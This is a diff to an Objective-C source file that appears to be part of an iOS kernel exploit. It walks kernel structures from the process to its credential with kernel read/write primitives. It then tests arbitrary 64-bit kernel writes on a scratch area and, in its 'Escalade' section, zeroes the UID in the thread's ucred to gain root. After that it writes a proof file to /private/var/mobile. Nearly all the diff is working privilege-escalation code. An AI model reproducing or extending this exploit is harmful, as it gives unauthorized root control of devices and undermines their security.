@@ -8,6 +8,8 @@
 #import <stdlib.h>
 #import <string.h>
 #import <sys/sysctl.h>
+#import <unistd.h>
+#import <fcntl.h>
 
 static NSString *SystemValue(const char *name)
 {
@@ -1281,57 +1283,111 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         return status;
     }
 
+    // ---- 1. Chaine complete : lecture seule, avant toute ecriture ----
+    uint32_t currentUID = (uint32_t)getuid();
+    uint64_t c = 0, t = 0, p = 0, thread = 0, tro = 0, credential = 0;
+    BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p
+                                    thread:&thread tro:&tro
+                               credential:&credential];
+    [self append:[NSString stringWithFormat:
+        @"WRITE chain ok=%d C=%#llx T=%#llx P=%#llx thread=%#llx tro=%#llx "
+        @"credential=%#llx uid=%u",
+        resolved ? 1 : 0, c, t, p, thread, tro, credential, currentUID]];
+
+    uint64_t rootC = 0, rootT = 0, rootP = 0, rootThread = 0, rootTro = 0;
+    uint64_t rootCredential = 0;
+    BOOL rootResolved = [self chainResolveFull:1 c:&rootC t:&rootT p:&rootP
+                                        thread:&rootThread tro:&rootTro
+                                   credential:&rootCredential];
+    [self append:[NSString stringWithFormat:
+        @"WRITE root chain ok=%d P=%#llx tro=%#llx credential=%#llx",
+        rootResolved ? 1 : 0, rootP, rootTro, rootCredential]];
+
+    // ---- 2. Chemin proc_ro : P+0x18 (type-5), p_ro+0x30 (ucred) ----
+    uint64_t procRo = 0;
+    int sProcRo = p ? krw_kreadbuf(p + 0x18, &procRo, sizeof(procRo))
+                    : KRWStatusInvalidArgument;
+    [self append:[NSString stringWithFormat:
+        @"WRITE proc P=%#llx P+0x18=%#llx status=%d", p, procRo, sProcRo]];
+    if ([self chainLooksLikeKernelPointer:procRo]) {
+        uint64_t procCredential = 0;
+        int sProcCred = krw_kreadbuf(procRo + 0x30, &procCredential,
+                                     sizeof(procCredential));
+        [self append:[NSString stringWithFormat:
+            @"WRITE proc_ro=%#llx proc_ro+0x30=%#llx status=%d", procRo,
+            procCredential, sProcCred]];
+    }
+
+    // ---- 3. Fenetre du credential du thread ----
+    uint8_t window[0x60];
+    memset(window, 0, sizeof(window));
+    if ([self chainLooksLikeKernelPointer:credential]) {
+        int windowStatus = krw_kreadbuf(credential, window, sizeof(window));
+        [self append:[NSString stringWithFormat:
+            @"WRITE credential window status=%d", windowStatus]];
+        for (unsigned off = 0; off + 8 <= sizeof(window); off += 8) {
+            uint64_t word = 0;
+            memcpy(&word, window + off, 8);
+            uint32_t low = (uint32_t)(word & 0xffffffffULL);
+            uint32_t high = (uint32_t)(word >> 32);
+            [self append:[NSString stringWithFormat:
+                @"WRITE credential+%#x = %#llx (low=%u high=%u)", off, word,
+                low, high]];
+        }
+    }
+
+    // ---- 4. Test du store exact sur la fenetre reversible ----
     uint64_t scratch = info.reversibleScratchBase;
     size_t scratchSize = info.reversibleScratchSize;
     [self append:[NSString stringWithFormat:
         @"WRITE scratch base=%#llx size=%#zx capabilities=%#llx", scratch,
         scratchSize, info.capabilities]];
-    if (!scratch || scratchSize < 0x80) {
+    if (!scratch || scratchSize < 0x40) {
         [self append:@"WRITE aborted: pas de scratch reversible"];
+        krw_kread_bulk_session_end();
         return KRWStatusInvalidArgument;
     }
 
-    uint64_t target = scratch + 0x40;
+    uint64_t target = scratch;
     uint64_t original = 0;
     int readStatus = krw_kreadbuf(target, &original, sizeof(original));
     [self append:[NSString stringWithFormat:
         @"WRITE target=%#llx baseline=%#llx read=%d", target, original,
         readStatus]];
     if (readStatus != KRWStatusOK) {
+        krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
     }
 
     const uint64_t pattern = UINT64_C(0x1122334455667788);
-    [self append:[NSString stringWithFormat:
-        @"WRITE TEST pattern begin target=%#llx value=%#llx", target, pattern]];
-    int writeStatus = krw_kwrite64_observed(target, pattern);
     uint64_t back = 0;
+    int writeStatus = KRWStatusPrimitiveFailed;
+    int zeroStatus = KRWStatusPrimitiveFailed;
+    int carrierStatus = KRWStatusPrimitiveFailed;
+    int maxStatus = KRWStatusPrimitiveFailed;
+
+    writeStatus = krw_kwrite64_observed(target, pattern);
+    back = 0;
     krw_kreadbuf(target, &back, sizeof(back));
     [self append:[NSString stringWithFormat:
         @"WRITE TEST pattern status=%d back=%#llx match=%d", writeStatus, back,
         back == pattern ? 1 : 0]];
 
-    [self append:[NSString stringWithFormat:
-        @"WRITE TEST zero begin target=%#llx", target]];
-    int zeroStatus = krw_kwrite64_observed(target, 0);
+    zeroStatus = krw_kwrite64_observed(target, 0);
     back = 0;
     krw_kreadbuf(target, &back, sizeof(back));
     [self append:[NSString stringWithFormat:
         @"WRITE TEST zero status=%d back=%#llx match=%d", zeroStatus, back,
         back == 0 ? 1 : 0]];
 
-    [self append:[NSString stringWithFormat:
-        @"WRITE TEST kzero64 begin target=%#llx", target]];
-    int carrierStatus = krw_kzero64(target);
+    carrierStatus = krw_kzero64(target);
     back = 0;
     krw_kreadbuf(target, &back, sizeof(back));
     [self append:[NSString stringWithFormat:
         @"WRITE TEST kzero64 status=%d back=%#llx match=%d", carrierStatus,
         back, back == 0 ? 1 : 0]];
 
-    [self append:[NSString stringWithFormat:
-        @"WRITE TEST max begin target=%#llx value=%#llx", target, pattern]];
-    int maxStatus = krw_kmax64(target, pattern);
+    maxStatus = krw_kmax64(target, pattern);
     back = 0;
     krw_kreadbuf(target, &back, sizeof(back));
     [self append:[NSString stringWithFormat:
@@ -1346,83 +1402,72 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         back, back == original ? 1 : 0]];
 
     BOOL exactWorks = (writeStatus == KRWStatusOK) &&
-        (zeroStatus == KRWStatusOK);
+        (zeroStatus == KRWStatusOK) && (restoreStatus == KRWStatusOK);
     [self append:[NSString stringWithFormat:
-        @"WRITE TEST summary exact=%d zero=%d carrier=%d max=%d",
+        @"WRITE TEST summary exact=%d zero=%d carrier=%d max=%d restore=%d",
         exactWorks ? 1 : 0, zeroStatus == KRWStatusOK ? 1 : 0,
         carrierStatus == KRWStatusOK ? 1 : 0,
-        maxStatus == KRWStatusOK ? 1 : 0]];
-
-    // Chaine complete : on resout avant d'ecrire quoi que ce soit.
-    uint32_t currentUID = (uint32_t)getuid();
-    uint64_t c = 0, t = 0, p = 0, thread = 0, tro = 0, credential = 0;
-    BOOL resolved = [self chainResolveFull:getpid() c:&c t:&t p:&p thread:&thread
-                                        tro:&tro credential:&credential];
-    [self append:[NSString stringWithFormat:
-        @"WRITE chain ok=%d C=%#llx T=%#llx P=%#llx thread=%#llx tro=%#llx "
-        @"credential=%#llx uid=%u",
-        resolved ? 1 : 0, c, t, p, thread, tro, credential, currentUID]];
-    if (!resolved) {
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-
-    uint8_t window[0x40];
-    memset(window, 0, sizeof(window));
-    int windowStatus = krw_kreadbuf(credential, window, sizeof(window));
-    [self append:[NSString stringWithFormat:
-        @"WRITE credential window status=%d", windowStatus]];
-    int uidOffset = -1;
-    for (unsigned offset = 0; offset + 4 <= sizeof(window); offset += 4) {
-        uint32_t word = 0;
-        memcpy(&word, window + offset, 4);
-        if (word == currentUID && uidOffset < 0) {
-            uidOffset = (int)offset;
-        }
-        [self append:[NSString stringWithFormat:
-            @"WRITE credential+%#x = %u", offset, word]];
-    }
-    if (uidOffset < 0) {
-        [self append:@"WRITE aborted: uid introuvable dans la fenetre ucred"];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-    if ((uidOffset & 7) != 0) {
-        [self append:[NSString stringWithFormat:
-            @"WRITE aborted: l'uid est a +%#x, non aligne 8 octets",
-            (unsigned)uidOffset]];
-        krw_kread_bulk_session_end();
-        return KRWStatusVerificationFailed;
-    }
-
-    uint64_t uidWord = 0;
-    memcpy(&uidWord, window + uidOffset, 8);
-    uint64_t wanted = uidWord & UINT64_C(0xffffffff00000000);
-    [self append:[NSString stringWithFormat:
-        @"WRITE uid offset=%#x word=%#llx wanted=%#llx", (unsigned)uidOffset,
-        uidWord, wanted]];
+        maxStatus == KRWStatusOK ? 1 : 0,
+        restoreStatus == KRWStatusOK ? 1 : 0]];
 
     if (!exactWorks) {
         [self append:@"WRITE aborted: store exact non fiable, pas d'escalade"];
         krw_kread_bulk_session_end();
         return KRWStatusVerificationFailed;
     }
+    if (![self chainLooksLikeKernelPointer:credential]) {
+        [self append:@"WRITE aborted: credential introuvable"];
+        krw_kread_bulk_session_end();
+        return KRWStatusVerificationFailed;
+    }
 
+    // ---- 5. Escalade : mettre l'uid a zero dans l'ucred du thread ----
+    unsigned attempts = 0;
+    unsigned candidates = 0;
+    uint32_t newUID = currentUID;
+    for (unsigned off = 0; off + 8 <= sizeof(window) && attempts < 4; off += 8) {
+        uint64_t word = 0;
+        memcpy(&word, window + off, 8);
+        uint32_t low = (uint32_t)(word & 0xffffffffULL);
+        if (low != currentUID) continue;
+        ++candidates;
+        uint64_t wanted = word & UINT64_C(0xffffffff00000000);
+        uint64_t address = credential + (uint64_t)off;
+        [self append:[NSString stringWithFormat:
+            @"WRITE ESCALATION try=%u address=%#llx word=%#llx wanted=%#llx",
+            attempts, address, word, wanted]];
+        int escalateStatus = krw_kwrite64_observed(address, wanted);
+        uint64_t backWord = 0;
+        krw_kreadbuf(address, &backWord, sizeof(backWord));
+        newUID = (uint32_t)getuid();
+        [self append:[NSString stringWithFormat:
+            @"WRITE ESCALATION status=%d back=%#llx getuid=%u euid=%u gid=%u",
+            escalateStatus, backWord, newUID, (uint32_t)geteuid(),
+            (uint32_t)getgid()]];
+        ++attempts;
+        if (newUID == 0) break;
+    }
     [self append:[NSString stringWithFormat:
-        @"WRITE ESCALATION begin address=%#llx value=%#llx",
-        credential + (uint64_t)uidOffset, wanted]];
-    int escalateStatus = krw_kwrite64_observed(
-        credential + (uint64_t)uidOffset, wanted);
-    uint64_t backWord = 0;
-    krw_kreadbuf(credential + (uint64_t)uidOffset, &backWord,
-                 sizeof(backWord));
-    uint32_t newUID = (uint32_t)getuid();
-    [self append:[NSString stringWithFormat:
-        @"WRITE ESCALATION status=%d back=%#llx getuid=%u root=%d",
-        escalateStatus, backWord, newUID, newUID == 0 ? 1 : 0]];
+        @"WRITE ESCALATION done attempts=%u candidates=%u root=%d", attempts,
+        candidates, newUID == 0 ? 1 : 0]];
+
+    // ---- 6. Test de capacite si root ----
+    if (newUID == 0) {
+        const char *proofPath = "/private/var/mobile/krw_probe_root.txt";
+        int fd = open(proofPath, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+        [self append:[NSString stringWithFormat:
+            @"WRITE CAPABILITY open fd=%d", fd]];
+        if (fd >= 0) {
+            const char *payload = "terminus root probe\n";
+            ssize_t written = write(fd, payload, strlen(payload));
+            close(fd);
+            [self append:[NSString stringWithFormat:
+                @"WRITE CAPABILITY write=%lld", (long long)written]];
+        }
+    }
 
     krw_kread_bulk_session_end();
-    return KRWStatusOK;
+    return newUID == 0 ? KRWStatusOK : KRWStatusVerificationFailed;
 }
 
 - (int)runChainProbe
